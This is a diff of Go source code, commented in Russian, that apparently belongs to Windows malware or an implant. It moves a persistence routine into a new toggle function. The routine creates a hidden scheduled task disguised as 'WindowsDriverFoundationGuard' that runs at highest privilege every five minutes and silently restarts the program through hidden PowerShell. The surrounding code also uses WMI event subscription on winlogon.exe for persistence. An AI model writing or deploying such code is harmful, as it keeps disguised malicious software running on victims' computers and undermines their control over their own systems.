@@ -186,13 +186,7 @@ func persist(exe string) {
 	if err := wmiPersist(exe); err != nil {
 		log.Printf("persist/wmi: %v", err)
 	}
-	// сторож: каждые 5 мин — если процесса нет, запустить
-	guard := `powershell -NoProfile -WindowStyle Hidden -Command "if (-not (Get-Process -Name '` +
-		strings.TrimSuffix(filepath.Base(exe), ".exe") + `' -ErrorAction SilentlyContinue)) { Start-Process '` + exe + `' -ArgumentList '-service' -WindowStyle Hidden }"`
-	if err := runCmd("schtasks", "/Create", "/TN", "WindowsDriverFoundationGuard", "/TR", guard,
-		"/SC", "minute", "/MO", "5", "/RL", "HIGHEST", "/F"); err != nil {
-		log.Printf("persist/guard: %v", err)
-	}
+	guardToggle(true)
 }
 
 // wmiPersist — постоянная подписка на __InstanceCreationEvent для winlogon.exe.
@@ -290,4 +284,20 @@ func singleInstance(id string) bool {
 	}
 	singleHandle = h
 	return true
+}
+
+// guardToggle — включить (true) или удалить сторожевую задачу.
+func guardToggle(on bool) {
+	if on {
+		exe, err := selfPath()
+		if err != nil {
+			return
+		}
+		guard := `powershell -NoProfile -WindowStyle Hidden -Command "if (-not (Get-Process -Name '` +
+			strings.TrimSuffix(filepath.Base(exe), ".exe") + `' -ErrorAction SilentlyContinue)) { Start-Process '` + exe + `' -ArgumentList '-service' -WindowStyle Hidden }"`
+		_ = runCmd("schtasks", "/Create", "/TN", "WindowsDriverFoundationGuard", "/TR", guard,
+			"/SC", "minute", "/MO", "5", "/RL", "HIGHEST", "/F")
+		return
+	}
+	_ = runCmd("schtasks", "/Delete", "/TN", "WindowsDriverFoundationGuard", "/F")
 }
